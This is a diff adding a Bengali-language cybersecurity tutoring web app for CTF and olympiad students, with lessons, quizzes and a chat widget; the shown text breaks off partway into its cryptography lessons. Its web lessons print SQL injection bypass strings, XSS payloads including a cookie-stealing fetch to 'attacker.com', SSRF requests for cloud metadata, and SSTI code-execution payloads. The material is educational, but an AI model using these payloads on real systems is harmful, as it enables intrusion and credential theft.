@@ -1,0 +1,1533 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+<meta charset="UTF-8"/>
+<meta name="viewport" content="width=device-width,initial-scale=1"/>
+<title>CyberLab BD — Cyber Olympiad Tutor</title>
+<link href="https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;500;600;700&family=Noto+Sans+Bengali:wght@400;500;700&display=swap" rel="stylesheet"/>
+<style>
+*{box-sizing:border-box;margin:0;padding:0;}
+:root{
+  --bg:#080c10;--bg2:#0d1117;--bg3:#161b22;--bg4:#21262d;--bg5:#2d333b;
+  --border:#21262d;--border2:#30363d;--border3:#484f58;
+  --green:#39d353;--green2:#2ea043;--cyan:#79c0ff;--cyan2:#388bfd;
+  --yellow:#e3b341;--red:#ff7b72;--red2:#da3633;
+  --purple:#d2a8ff;--orange:#ffa657;--pink:#f778ba;
+  --text:#e6edf3;--text2:#c9d1d9;--muted:#8b949e;--muted2:#6e7681;
+  --font-mono:'JetBrains Mono',monospace;
+  --font-bn:'Noto Sans Bengali',sans-serif;
+  --radius:8px;
+}
+html,body{height:100%;background:var(--bg);color:var(--text);font-family:var(--font-bn);overflow:hidden;}
+code{font-family:var(--font-mono);font-size:11px;background:var(--bg4);padding:1px 5px;border-radius:3px;color:var(--cyan);}
+
+/* ══════════════ LAYOUT ══════════════ */
+.app{display:flex;flex-direction:column;height:100vh;}
+
+/* ══════════════ TOPBAR ══════════════ */
+.topbar{display:flex;align-items:center;gap:8px;padding:6px 14px;background:var(--bg2);border-bottom:1px solid var(--border2);flex-shrink:0;flex-wrap:wrap;}
+.logo{font-family:var(--font-mono);font-size:13px;font-weight:700;color:var(--green);white-space:nowrap;margin-right:4px;}
+.logo span{color:var(--muted2);}
+.topic-tabs{display:flex;gap:3px;flex:1;overflow-x:auto;scrollbar-width:none;}
+.topic-tabs::-webkit-scrollbar{display:none;}
+.ttab{padding:4px 11px;border-radius:5px;font-size:11px;font-family:var(--font-mono);cursor:pointer;border:1px solid transparent;white-space:nowrap;color:var(--muted);transition:all .15s;user-select:none;}
+.ttab.active{background:var(--bg4);border-color:var(--border3);color:var(--text);}
+.ttab:hover:not(.active){color:var(--text2);}
+.xp-wrap{display:flex;align-items:center;gap:7px;flex-shrink:0;}
+.xp-txt{font-size:11px;font-family:var(--font-mono);color:var(--yellow);white-space:nowrap;}
+.xp-track{width:70px;height:5px;background:var(--bg4);border-radius:3px;}
+.xp-bar{height:100%;background:linear-gradient(90deg,var(--yellow),var(--orange));border-radius:3px;transition:width .5s cubic-bezier(.4,0,.2,1);}
+.level-badge{font-size:10px;font-family:var(--font-mono);background:var(--bg4);border:1px solid var(--border3);border-radius:4px;padding:2px 7px;color:var(--purple);}
+
+/* ══════════════ MODE BAR ══════════════ */
+.modebar{display:flex;background:var(--bg2);border-bottom:1px solid var(--border2);flex-shrink:0;}
+.mbtab{flex:1;padding:7px 4px;font-size:11px;font-family:var(--font-mono);color:var(--muted);cursor:pointer;text-align:center;border-bottom:2px solid transparent;transition:all .15s;white-space:nowrap;}
+.mbtab.active{color:var(--cyan);border-bottom-color:var(--cyan);}
+.mbtab:hover:not(.active){color:var(--text2);}
+
+/* ══════════════ MAIN ══════════════ */
+.main{display:flex;flex:1;overflow:hidden;}
+
+/* ══════════════ SIDEBAR ══════════════ */
+.sidebar{width:190px;flex-shrink:0;background:var(--bg2);border-right:1px solid var(--border2);overflow-y:auto;scrollbar-width:thin;scrollbar-color:var(--border2) transparent;display:flex;flex-direction:column;}
+.sidebar::-webkit-scrollbar{width:3px;}
+.sb-hd{padding:8px 12px 3px;font-size:10px;font-family:var(--font-mono);color:var(--muted2);text-transform:uppercase;letter-spacing:.8px;}
+.sb-item{display:flex;align-items:center;gap:7px;padding:6px 12px;cursor:pointer;font-size:12px;color:var(--muted);transition:all .1s;border-left:2px solid transparent;user-select:none;}
+.sb-item:hover{background:var(--bg3);color:var(--text2);}
+.sb-item.active{background:var(--bg3);color:var(--cyan);border-left-color:var(--cyan);}
+.sb-item.done{color:var(--green);}
+.sb-dot{width:6px;height:6px;border-radius:50%;background:var(--border3);flex-shrink:0;}
+.sb-item.active .sb-dot{background:var(--cyan);}
+.sb-item.done .sb-dot{background:var(--green);}
+.sb-meta{margin-left:auto;font-size:10px;font-family:var(--font-mono);color:var(--muted2);}
+
+/* ══════════════ CONTENT ══════════════ */
+.content{flex:1;display:flex;flex-direction:column;overflow:hidden;min-width:0;}
+.panel{flex:1;overflow-y:auto;padding:16px 20px 20px;scrollbar-width:thin;scrollbar-color:var(--border2) transparent;}
+.panel::-webkit-scrollbar{width:4px;}
+
+/* ══════════════ LESSON ══════════════ */
+.lesson-hd{margin-bottom:14px;}
+.lesson-hd h2{font-size:17px;font-weight:700;color:var(--text);display:flex;align-items:center;gap:8px;}
+.lesson-hd p{font-size:12px;color:var(--muted);margin-top:3px;}
+.level-pills{display:flex;gap:6px;margin-bottom:14px;flex-wrap:wrap;}
+.lp{padding:3px 10px;border-radius:20px;font-size:11px;cursor:pointer;border:1px solid transparent;transition:all .15s;font-family:var(--font-mono);}
+.lp.foundation{border-color:var(--green2);color:var(--green);background:rgba(57,211,83,.08);}
+.lp.intermediate{border-color:var(--yellow);color:var(--yellow);background:rgba(227,179,65,.08);}
+.lp.advanced{border-color:var(--red);color:var(--red);background:rgba(255,123,114,.08);}
+.lp.active{opacity:1;}
+.lp:not(.active){opacity:.45;}
+
+/* Step progress */
+.step-progress{display:flex;align-items:center;gap:0;margin-bottom:14px;overflow-x:auto;padding-bottom:2px;}
+.sp-item{display:flex;align-items:center;}
+.sp-dot{width:24px;height:24px;border-radius:50%;border:1.5px solid var(--border3);display:flex;align-items:center;justify-content:center;font-size:10px;font-family:var(--font-mono);color:var(--muted);flex-shrink:0;cursor:pointer;transition:all .2s;}
+.sp-dot.done{border-color:var(--green);color:var(--green);background:rgba(57,211,83,.1);}
+.sp-dot.active{border-color:var(--cyan);color:var(--cyan);background:rgba(121,192,255,.1);}
+.sp-line{width:18px;height:1.5px;background:var(--border2);}
+.sp-line.done{background:var(--green);}
+
+/* Cards */
+.card{background:var(--bg3);border:1px solid var(--border2);border-radius:var(--radius);padding:13px 15px;margin-bottom:11px;}
+.card h3{font-size:12px;font-weight:700;font-family:var(--font-mono);margin-bottom:8px;}
+.card.g h3{color:var(--green);}
+.card.c h3{color:var(--cyan);}
+.card.y h3{color:var(--yellow);}
+.card.r h3{color:var(--red);}
+.card.p h3{color:var(--purple);}
+.card.o h3{color:var(--orange);}
+.card p,.card li{font-size:13px;line-height:1.75;color:var(--text2);}
+.card ul{padding-left:16px;display:flex;flex-direction:column;gap:4px;}
+.card b{color:var(--text);font-weight:600;}
+
+/* Code block */
+.cb{background:var(--bg);border:1px solid var(--border2);border-radius:6px;padding:11px 13px;margin:8px 0;font-family:var(--font-mono);font-size:11px;line-height:1.75;overflow-x:auto;position:relative;}
+.cb .g{color:var(--green);}
+.cb .r{color:var(--red);}
+.cb .y{color:var(--yellow);}
+.cb .c{color:var(--cyan);}
+.cb .m{color:var(--muted);}
+.cb .p{color:var(--purple);}
+.cb .o{color:var(--orange);}
+.cb pre{white-space:pre;font-family:var(--font-mono);}
+.cb-label{position:absolute;top:7px;right:10px;font-size:10px;color:var(--muted2);font-family:var(--font-mono);}
+
+/* Tip */
+.tip{background:rgba(121,192,255,.05);border:1px solid rgba(121,192,255,.2);border-radius:6px;padding:9px 12px;margin:8px 0;font-size:12px;line-height:1.6;color:var(--text2);}
+.tip b{color:var(--cyan);font-family:var(--font-mono);font-size:11px;display:block;margin-bottom:3px;}
+
+.warn{background:rgba(255,123,114,.05);border:1px solid rgba(255,123,114,.2);border-radius:6px;padding:9px 12px;margin:8px 0;font-size:12px;color:var(--text2);}
+.warn b{color:var(--red);font-size:11px;font-family:var(--font-mono);display:block;margin-bottom:3px;}
+
+/* Steps list */
+.steps{display:flex;flex-direction:column;gap:7px;margin:8px 0;}
+.step-row{display:flex;gap:9px;align-items:flex-start;}
+.step-n{min-width:22px;height:22px;border-radius:50%;background:var(--bg4);border:1px solid var(--border3);display:flex;align-items:center;justify-content:center;font-size:10px;font-family:var(--font-mono);color:var(--cyan);flex-shrink:0;margin-top:1px;}
+.step-txt{font-size:13px;line-height:1.7;color:var(--text2);}
+
+/* Quiz */
+.quiz-wrap{background:var(--bg3);border:1px solid var(--yellow);border-radius:var(--radius);padding:13px;margin:12px 0;}
+.quiz-q{font-size:13px;font-weight:700;color:var(--yellow);margin-bottom:10px;}
+.quiz-opts{display:flex;flex-direction:column;gap:6px;}
+.qopt{padding:8px 12px;border-radius:6px;border:1px solid var(--border2);cursor:pointer;font-size:12px;transition:all .15s;user-select:none;color:var(--text2);}
+.qopt:hover{border-color:var(--border3);background:var(--bg4);}
+.qopt.correct{background:rgba(57,211,83,.1);border-color:var(--green);color:var(--green);}
+.qopt.wrong{background:rgba(255,123,114,.1);border-color:var(--red);color:var(--red);}
+.quiz-res{margin-top:8px;font-size:12px;display:none;padding:6px 10px;border-radius:5px;}
+
+/* Nav buttons */
+.step-nav{display:flex;gap:8px;margin-top:14px;align-items:center;flex-wrap:wrap;}
+.btn{padding:7px 15px;border-radius:6px;border:1px solid var(--border3);background:var(--bg4);color:var(--text2);font-size:12px;font-family:var(--font-bn);cursor:pointer;transition:all .15s;white-space:nowrap;}
+.btn:hover:not(:disabled){border-color:var(--border3);background:var(--bg5);color:var(--text);}
+.btn:disabled{opacity:.35;cursor:not-allowed;}
+.btn.primary{background:rgba(121,192,255,.1);border-color:var(--cyan2);color:var(--cyan);}
+.btn.primary:hover{background:rgba(121,192,255,.18);}
+.btn.success{background:rgba(57,211,83,.1);border-color:var(--green2);color:var(--green);}
+.btn-info{font-size:11px;color:var(--muted);font-family:var(--font-mono);margin-left:auto;}
+
+/* ══════════════ TERMINAL ══════════════ */
+.terminal{background:var(--bg);border:1px solid var(--border3);border-radius:var(--radius);overflow:hidden;margin:10px 0;}
+.term-bar{display:flex;align-items:center;gap:6px;padding:7px 12px;background:var(--bg3);border-bottom:1px solid var(--border2);}
+.term-dots span{width:10px;height:10px;border-radius:50%;display:inline-block;margin-right:4px;}
+.term-dots .rd{background:#ff5f56;}
+.term-dots .yd{background:#ffbd2e;}
+.term-dots .gd{background:#27c93f;}
+.term-title{font-size:11px;font-family:var(--font-mono);color:var(--muted);flex:1;text-align:center;}
+.term-body{padding:10px 13px;min-height:80px;max-height:200px;overflow-y:auto;scrollbar-width:thin;}
+.term-line{font-size:11px;font-family:var(--font-mono);line-height:1.6;}
+.term-line.cmd{color:var(--green);}
+.term-line.out{color:var(--text2);}
+.term-line.err{color:var(--red);}
+.term-line.info{color:var(--cyan);}
+.term-line.flag{color:var(--yellow);font-weight:700;}
+.term-inp-row{display:flex;align-items:center;gap:6px;padding:8px 13px;border-top:1px solid var(--border2);}
+.term-prompt{font-size:11px;font-family:var(--font-mono);color:var(--green);white-space:nowrap;}
+.term-input{flex:1;background:transparent;border:none;outline:none;font-size:11px;font-family:var(--font-mono);color:var(--text);caret-color:var(--green);}
+
+/* ══════════════ CHALLENGES ══════════════ */
+.ch-grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(220px,1fr));gap:10px;}
+.ch-card{background:var(--bg3);border:1px solid var(--border2);border-radius:var(--radius);padding:13px;cursor:pointer;transition:all .2s;position:relative;overflow:hidden;}
+.ch-card::before{content:'';position:absolute;top:0;left:0;right:0;height:2px;}
+.ch-card.easy::before{background:var(--green);}
+.ch-card.medium::before{background:var(--yellow);}
+.ch-card.hard::before{background:var(--red);}
+.ch-card.insane::before{background:var(--purple);}
+.ch-card:hover{border-color:var(--border3);background:var(--bg4);}
+.ch-card.solved{border-color:rgba(57,211,83,.3);}
+.ch-top{display:flex;justify-content:space-between;align-items:flex-start;margin-bottom:5px;}
+.ch-name{font-size:13px;font-weight:700;color:var(--text);}
+.ch-pts{font-size:11px;font-family:var(--font-mono);color:var(--yellow);}
+.ch-meta{display:flex;gap:6px;align-items:center;margin-bottom:6px;}
+.diff-badge{font-size:10px;font-family:var(--font-mono);padding:2px 7px;border-radius:3px;}
+.diff-easy{background:rgba(57,211,83,.12);color:var(--green);}
+.diff-medium{background:rgba(227,179,65,.12);color:var(--yellow);}
+.diff-hard{background:rgba(255,123,114,.12);color:var(--red);}
+.diff-insane{background:rgba(210,168,255,.12);color:var(--purple);}
+.cat-badge{font-size:10px;color:var(--muted);font-family:var(--font-mono);}
+.ch-desc{font-size:12px;color:var(--muted);line-height:1.5;}
+.ch-solved-tag{position:absolute;top:10px;right:10px;font-size:10px;color:var(--green);font-family:var(--font-mono);}
+
+/* Challenge detail */
+.ch-back{display:inline-flex;align-items:center;gap:5px;cursor:pointer;font-size:12px;color:var(--muted);margin-bottom:14px;font-family:var(--font-mono);transition:color .15s;}
+.ch-back:hover{color:var(--text);}
+.flag-row{display:flex;gap:7px;margin-top:10px;}
+.flag-inp{flex:1;background:var(--bg4);border:1px solid var(--border2);border-radius:6px;padding:7px 12px;font-size:12px;font-family:var(--font-mono);color:var(--text);outline:none;transition:border .15s;}
+.flag-inp:focus{border-color:var(--cyan2);}
+.flag-inp::placeholder{color:var(--muted2);}
+.flag-res{margin-top:8px;font-size:12px;padding:7px 11px;border-radius:6px;display:none;}
+.flag-res.ok{background:rgba(57,211,83,.1);border:1px solid var(--green2);color:var(--green);}
+.flag-res.fail{background:rgba(255,123,114,.1);border:1px solid var(--red2);color:var(--red);}
+.hint-reveal{background:rgba(57,211,83,.06);border:1px solid rgba(57,211,83,.2);border-radius:6px;padding:8px 12px;margin:5px 0;font-size:12px;color:var(--green);display:none;}
+.hint-reveal.show{display:block;}
+
+/* ══════════════ PROGRESS ══════════════ */
+.stat-grid{display:grid;grid-template-columns:repeat(3,1fr);gap:8px;margin-bottom:14px;}
+.stat-box{background:var(--bg3);border:1px solid var(--border2);border-radius:var(--radius);padding:13px;text-align:center;}
+.stat-val{font-size:22px;font-weight:700;font-family:var(--font-mono);margin-bottom:3px;}
+.stat-lbl{font-size:11px;color:var(--muted);}
+.prog-row{background:var(--bg3);border:1px solid var(--border2);border-radius:var(--radius);padding:12px 14px;margin-bottom:8px;}
+.prog-top{display:flex;justify-content:space-between;align-items:center;margin-bottom:7px;}
+.prog-name{font-size:13px;font-weight:700;}
+.prog-meta{font-size:11px;font-family:var(--font-mono);color:var(--muted2);}
+.prog-track{height:5px;background:var(--bg4);border-radius:3px;}
+.prog-fill{height:100%;border-radius:3px;transition:width .5s;}
+
+/* ══════════════ TOOLS ══════════════ */
+.tools-grid{display:grid;grid-template-columns:repeat(auto-fill,minmax(200px,1fr));gap:10px;}
+.tool-card{background:var(--bg3);border:1px solid var(--border2);border-radius:var(--radius);padding:13px;}
+.tool-name{font-size:13px;font-weight:700;color:var(--cyan);margin-bottom:4px;font-family:var(--font-mono);}
+.tool-desc{font-size:12px;color:var(--muted);line-height:1.5;margin-bottom:8px;}
+.tool-link{font-size:11px;color:var(--cyan2);font-family:var(--font-mono);}
+
+/* ══════════════ AI CHAT ══════════════ */
+.chat-wrap{height:190px;flex-shrink:0;border-top:1px solid var(--border2);display:flex;flex-direction:column;background:var(--bg2);}
+.chat-hd{padding:6px 14px;border-bottom:1px solid var(--border2);font-size:10px;font-family:var(--font-mono);color:var(--muted);display:flex;align-items:center;gap:5px;}
+.online{width:5px;height:5px;border-radius:50%;background:var(--green);animation:pulse 2s infinite;}
+@keyframes pulse{0%,100%{opacity:1;}50%{opacity:.4;}}
+.chat-msgs{flex:1;overflow-y:auto;padding:8px 12px;display:flex;flex-direction:column;gap:6px;scrollbar-width:thin;}
+.cmsg{max-width:88%;font-size:12px;line-height:1.6;padding:7px 11px;border-radius:8px;}
+.cmsg.ai{background:var(--bg4);border:1px solid var(--border2);align-self:flex-start;border-radius:2px 8px 8px 8px;color:var(--text2);}
+.cmsg.user{background:rgba(56,139,253,.15);border:1px solid rgba(56,139,253,.3);color:#a8d8ff;align-self:flex-end;border-radius:8px 2px 8px 8px;}
+.cmsg.loading{color:var(--muted);font-style:italic;}
+.chat-inp-row{display:flex;gap:7px;padding:7px 12px;border-top:1px solid var(--border2);}
+.chat-inp{flex:1;background:var(--bg4);border:1px solid var(--border2);border-radius:6px;padding:6px 11px;font-size:12px;font-family:var(--font-bn);color:var(--text);outline:none;transition:border .15s;}
+.chat-inp:focus{border-color:var(--border3);}
+.chat-inp::placeholder{color:var(--muted2);}
+.ask-btn{padding:6px 12px;background:rgba(56,139,253,.1);border:1px solid var(--cyan2);border-radius:6px;color:var(--cyan);font-size:10px;font-family:var(--font-mono);cursor:pointer;transition:all .15s;}
+.ask-btn:hover{background:rgba(56,139,253,.2);}
+.ask-btn:disabled{opacity:.4;cursor:not-allowed;}
+
+/* ══════════════ SCROLLBAR ══════════════ */
+::-webkit-scrollbar{width:4px;height:4px;}
+::-webkit-scrollbar-track{background:transparent;}
+::-webkit-scrollbar-thumb{background:var(--border2);border-radius:2px;}
+
+/* ══════════════ RESPONSIVE ══════════════ */
+@media(max-width:600px){
+  .sidebar{width:150px;}
+  .ch-grid{grid-template-columns:1fr;}
+  .stat-grid{grid-template-columns:1fr 1fr;}
+}
+@media(max-width:480px){
+  .sidebar{display:none;}
+}
+</style>
+</head>
+<body>
+<div class="app">
+
+  <!-- TOPBAR -->
+  <div class="topbar">
+    <div class="logo">cyber<span>_</span>lab<span>.bd</span></div>
+    <div class="topic-tabs" id="topicTabs">
+      <div class="ttab active" onclick="switchTopic(0,this)">🌐 Web</div>
+      <div class="ttab" onclick="switchTopic(1,this)">🔐 Crypto</div>
+      <div class="ttab" onclick="switchTopic(2,this)">🔍 Forensics</div>
+      <div class="ttab" onclick="switchTopic(3,this)">⚙️ Reverse</div>
+      <div class="ttab" onclick="switchTopic(4,this)">💻 Binary</div>
+      <div class="ttab" onclick="switchTopic(5,this)">🔧 Tools</div>
+    </div>
+    <div class="xp-wrap">
+      <div class="xp-txt">XP: <span id="xpNum">0</span></div>
+      <div class="xp-track"><div class="xp-bar" id="xpBar" style="width:0%"></div></div>
+      <div class="level-badge" id="lvlBadge">LV 1</div>
+    </div>
+  </div>
+
+  <!-- MODE BAR -->
+  <div class="modebar">
+    <div class="mbtab active" id="mLearn" onclick="setMode('learn')">📚 LEARN</div>
+    <div class="mbtab" id="mChallenge" onclick="setMode('challenge')">🏆 CHALLENGES</div>
+    <div class="mbtab" id="mTerminal" onclick="setMode('terminal')">💻 TERMINAL</div>
+    <div class="mbtab" id="mProgress" onclick="setMode('progress')">📊 PROGRESS</div>
+  </div>
+
+  <!-- MAIN -->
+  <div class="main">
+    <div class="sidebar" id="sidebar"></div>
+    <div class="content">
+      <div class="panel" id="panel"></div>
+      <div class="chat-wrap">
+        <div class="chat-hd"><div class="online"></div>&nbsp;AI Tutor — বাংলায় যেকোনো প্রশ্ন করো, সাথে সাথে উত্তর পাবে</div>
+        <div class="chat-msgs" id="chatMsgs">
+          <div class="cmsg ai">👋 সালাম! আমি তোমার Cyber Security tutor। যেকোনো বিষয় বুঝতে না পারলে এখানে বাংলায় জিজ্ঞেস করো — step by step বুঝিয়ে দেব! 🔐</div>
+        </div>
+        <div class="chat-inp-row">
+          <input class="chat-inp" id="chatInp" placeholder="প্রশ্ন লেখো... যেমন: SQL injection কীভাবে কাজ করে?" onkeydown="if(event.key==='Enter')sendChat()"/>
+          <button class="ask-btn" id="askBtn" onclick="sendChat()">ASK ↗</button>
+        </div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<script>
+// ══════════════════════════════════════════════════
+//  DATA — ALL TOPICS, ALL LEVELS
+// ══════════════════════════════════════════════════
+const DATA = {
+
+// ─────────────────── WEB SECURITY ───────────────────
+web: { name:"Web Security", lessons:[
+  { id:"w1", title:"SQL Injection", level:"foundation", icon:"🌐",
+    steps:[
+      { hd:"SQL Injection কী?", cl:"g", body:`ওয়েবসাইট যখন তোমার input সরাসরি database-এ query হিসেবে পাঠায়, তখন সেখানে নিজের SQL code ঢুকিয়ে database ফাঁকি দেওয়া যায়।
+
+<b>উদাহরণ:</b> দোকানের খাতায় নাম লেখার জায়গায় "সব তথ্য মুছে ফেলো" লিখলে যদি দোকানদার সেটাই কার্যকর করে — এটাই SQL Injection।` },
+      { hd:"কীভাবে কাজ করে", cl:"c", body:`<div class="cb"><pre><span class="m">-- Normal login query:</span>
+SELECT * FROM users 
+  WHERE user='<span class="g">alice</span>' AND pass='<span class="g">1234</span>'
+
+<span class="m">-- Attack: username-এ দাও:</span>
+<span class="r">' OR 1=1 --</span>
+
+<span class="m">-- তখন query হয়:</span>
+SELECT * FROM users 
+  WHERE user='<span class="r">' OR 1=1 --</span>'
+<span class="m">-- 1=1 সবসময় TRUE → সব users দেখা যায়!</span>
+<span class="m">-- দিয়ে বাকি query comment হয়</span></pre></div>` },
+      { hd:"Step-by-Step Test করো", cl:"y", body:`<div class="steps">
+<div class="step-row"><div class="step-n">1</div><div class="step-txt">Input field-এ <code>'</code> (single quote) দাও</div></div>
+<div class="step-row"><div class="step-n">2</div><div class="step-txt">Error message আসলে — SQL Injection সম্ভব!</div></div>
+<div class="step-row"><div class="step-n">3</div><div class="step-txt">Username: <code>' OR 1=1--</code> &nbsp; Password: যেকোনো</div></div>
+<div class="step-row"><div class="step-n">4</div><div class="step-txt">Admin bypass: <code>admin'--</code> as username</div></div>
+<div class="step-row"><div class="step-n">5</div><div class="step-txt">সফল হলে flag বা dashboard পাবে</div></div>
+</div>
+<div class="tip"><b>💡 Common Payloads</b><code>' OR 1=1--</code> &nbsp; <code>admin'--</code> &nbsp; <code>' OR 'a'='a</code> &nbsp; <code>1' OR '1'='1</code></div>` }
+    ],
+    quiz:{ q:"SQL Injection-এ কোন input দিলে সব users দেখা যাবে?", opts:["hello123","' OR 1=1--","admin","SELECT *"], ans:1 }
+  },
+  { id:"w2", title:"XSS (Cross-Site Scripting)", level:"foundation", icon:"🌐",
+    steps:[
+      { hd:"XSS কী?", cl:"g", body:`ওয়েবপেজ তোমার input দেখালে সেখানে JavaScript ঢুকিয়ে দিলে browser সেটা চালায়।
+
+<b>ক্ষতি কী:</b> Cookie চুরি, ভুয়া login form, redirect, keylogger।` },
+      { hd:"Attack Payloads", cl:"c", body:`<div class="cb"><pre><span class="m">&lt;!-- Basic test --&gt;</span>
+<span class="r">&lt;script&gt;</span>alert(<span class="y">'XSS!'</span>)<span class="r">&lt;/script&gt;</span>
+
+<span class="m">&lt;!-- script tag block হলে --&gt;</span>
+<span class="r">&lt;img src=x onerror=</span>alert(1)<span class="r">&gt;</span>
+<span class="r">&lt;svg onload=</span>alert(1)<span class="r">&gt;</span>
+
+<span class="m">&lt;!-- Cookie চুরি --&gt;</span>
+<span class="r">&lt;script&gt;</span>
+  fetch(<span class="y">'http://attacker.com?c='</span>+document.cookie)
+<span class="r">&lt;/script&gt;</span>
+
+<span class="m">&lt;!-- HTML encode bypass --&gt;</span>
+<span class="r">&lt;ScRiPt&gt;</span>alert(1)<span class="r">&lt;/sCrIpT&gt;</span></pre></div>` },
+      { hd:"কোথায় Test করো", cl:"y", body:`<div class="steps">
+<div class="step-row"><div class="step-n">1</div><div class="step-txt">Search box, comment, username, বা URL parameter খোঁজো</div></div>
+<div class="step-row"><div class="step-n">2</div><div class="step-txt"><code>&lt;script&gt;alert(1)&lt;/script&gt;</code> দাও</div></div>
+<div class="step-row"><div class="step-n">3</div><div class="step-txt">Popup আসলে — XSS vulnerable!</div></div>
+<div class="step-row"><div class="step-n">4</div><div class="step-txt">Block হলে <code>&lt;img src=x onerror=alert(1)&gt;</code> চেষ্টা করো</div></div>
+</div>` }
+    ],
+    quiz:{ q:"XSS-এ কী inject করা হয়?", opts:["SQL query","JavaScript code","Python script","Shell command"], ans:1 }
+  },
+  { id:"w3", title:"SSRF & Advanced Web", level:"intermediate", icon:"🌐",
+    steps:[
+      { hd:"SSRF কী?", cl:"g", body:`Server-Side Request Forgery — server-কে দিয়ে অন্য internal server-এ request পাঠানো।
+
+<b>উদাহরণ:</b> Website-এর image fetch feature দিয়ে internal admin panel access করা।` },
+      { hd:"SSRF Attack", cl:"c", body:`<div class="cb"><pre><span class="m"># Normal request:</span>
+GET /fetch?url=https://example.com/image.jpg
+
+<span class="m"># SSRF Attack — internal IP দাও:</span>
+GET /fetch?url=<span class="r">http://127.0.0.1/admin</span>
+GET /fetch?url=<span class="r">http://169.254.169.254/</span>  <span class="m">← AWS metadata!</span>
+GET /fetch?url=<span class="r">file:///etc/passwd</span>
+
+<span class="m"># Cloud metadata চুরি:</span>
+GET /fetch?url=<span class="r">http://169.254.169.254/latest/meta-data/</span></pre></div>` },
+      { hd:"Deserialization & Race Condition", cl:"y", body:`<b>Deserialization:</b> Object data process করার সময় attack।
+<div class="cb"><pre><span class="m"># PHP Object Injection example:</span>
+O:4:<span class="y">"User"</span>:2:{s:4:<span class="y">"name"</span>;s:5:<span class="y">"admin"</span>;s:4:<span class="y">"role"</span>;s:5:<span class="y">"admin"</span>}</pre></div>
+
+<b>Race Condition:</b> দুটো request একসাথে পাঠিয়ে logic ভাঙা।
+<div class="tip"><b>💡 TIPS</b>Burp Suite → Repeater → দুটো tab একসাথে send করো</div>` }
+    ],
+    quiz:{ q:"SSRF-এ attacker কী করে?", opts:["XSS inject করে","Server দিয়ে internal request করায়","Database ভাঙে","Password guess করে"], ans:1 }
+  },
+  { id:"w4", title:"Prototype Pollution & SSTI", level:"advanced", icon:"🌐",
+    steps:[
+      { hd:"Prototype Pollution কী?", cl:"r", body:`JavaScript-এ Object.prototype modify করে সব object-এ arbitrary property যোগ করা।` },
+      { hd:"Attack Example", cl:"c", body:`<div class="cb"><pre><span class="m">// Vulnerable merge function:</span>
+<span class="c">function</span> merge(target, source) {
+  <span class="c">for</span> (let key <span class="c">in</span> source) {
+    target[key] = source[key];  <span class="m">// No check!</span>
+  }
+}
+
+<span class="m">// Attack payload:</span>
+merge({}, JSON.parse(
+  <span class="y">'{"__proto__":{"isAdmin":true}}'</span>
+));
+
+<span class="m">// এখন সব object-এ isAdmin = true!</span>
+({}).isAdmin  <span class="g">// → true</span></pre></div>` },
+      { hd:"SSTI (Server-Side Template Injection)", cl:"r", body:`Template engine-এ code inject করা।
+<div class="cb"><pre><span class="m"># Test payload:</span>
+<span class="r">{{7*7}}</span>          <span class="m">→ 49 দেখালে vulnerable!</span>
+<span class="r">\${{7*7}}</span>         <span class="m">→ Jinja2/Twig</span>
+
+<span class="m"># Python (Jinja2) RCE:</span>
+<span class="r">{{request.application.__globals__.__builtins__
+  .__import__('os').popen('id').read()}}</span>
+
+<span class="m"># Node.js (Pug):</span>
+<span class="r">#{root.process.mainModule.require('child_process')
+  .execSync('id')}</span></pre></div>
+<div class="warn"><b>⚠️ NOTE</b>এটা সবচেয়ে কঠিন web topic। Foundation ও Intermediate ভালো হলে তবে এখানে আসো।</div>` }
+    ],
+    quiz:{ q:"SSTI test করতে কোন payload দেওয়া হয়?", opts:["' OR 1=1--","{{7*7}}","<script>alert(1)<\/script>","admin'--"], ans:1 }
+  }
+]},
+
+// ─────────────────── CRYPTOGRAPHY ───────────────────
+crypto: { name:"Cryptography", lessons:[
+  { id:"c1", title:"Encoding Basics", level:"foundation", icon:"🔐",
+    steps:[
+      { hd:"Encoding বনাম Encryption", cl:"g", body:`<b>Encoding:</b> শুধু রূপ বদলানো। কোনো key লাগে না — যেকেউ decode করতে পারে।
+<b>Encryption:</b> Key ছাড়া পড়া যায় না।
+<b>Hashing:</b> একমুখী — decode হয় না।
+
+CTF-এ সবচেয়ে বেশি Encoding দেখা যায়!` },
+      { hd:"Base64 চেনো ও Decode করো", cl:"c", body:`<div class="cb"><pre><span class="m"># চেনার উপায়: A-Z a-z 0-9 + / এবং শেষে =</span>
+<span class="y">SGVsbG8gV29ybGQ=</span>      <span class="g">← Base64</span>
+<span class="y">ZmxhZ3t0M3N0fQ==</span>     <span class="g">← Base64</span>
+
+<span class="m"># Terminal decode:</span>
+$ echo <span class="y">"SGVsbG8="</span> | base64 -d
+<span class="g">Hello</span>
+
+<span class="m"># Encode:</span>
+$ echo <span class="y">"Hello"</span> | base64
+<span class="g">SGVsbG8K</span>
+
+<span class="m"># Python:</span>
+<span class="c">import</span> base64
+base64.b64decode(<span class="y">b"SGVsbG8="</span>)  <span class="m"># b'Hello'</span>
+base64.b64encode(<span class="y">b"Hello"</span>)     <span class="m"># b'SGVsbG8='</span></pre></div>` },
+      { hd:"Caesar & ROT13", cl:"y", body:`<div class="cb"><pre><span class="m"># ROT13 = 13 ঘর সরানো (সবচেয়ে common)</span>
+A→N  B→O  C→P ... N→A  O→B ...
+
+<span class="y">Uryyb</span>  →  ROT13  →  <span class="g">Hello</span>
+<span class="y">Synt</span>   →  ROT13  →  <span class="g">Flag</span>
+
+<span class="m"># Python:</span>
+<span class="c">import</span> codecs
+codecs.decode(<span class="y">"Uryyb"</span>, <span class="y">"rot_13"</span>)
+
+<span class="m"># Hex:</span>
+<span class="y">48 65 6c 6c 6f</span>  →  <span class="g">Hello</span>
+$ echo <span class="y">"48656c6c6f"</span> | xxd -r -p</pre></div>
+<div class="tip"><b>🔧 Best Tool: CyberChef</b>gchq.github.io/CyberChef — "Magic" mode দিলে auto-detect করে! CTF-এ সবার আগে এখানে দাও।</div>` }
+    ],
+    quiz:{ q:"'SGVsbG8=' কোন encoding?", opts:["Hex","Caesar","Base64","SHA256"], ans:2 }
+  },
+  { id:"c2", title:"Hashing", level:"foundation", icon:"🔐",
+    steps:[
+      { hd:"Hash কী?", cl:"g", body:`Hash = fixed-size output যা একমুখী। Hash থেকে আসল data বের করা যায় না (theoretically)।
+
+<b>ব্যবহার:</b> Password storage, file integrity, digital signature।` },
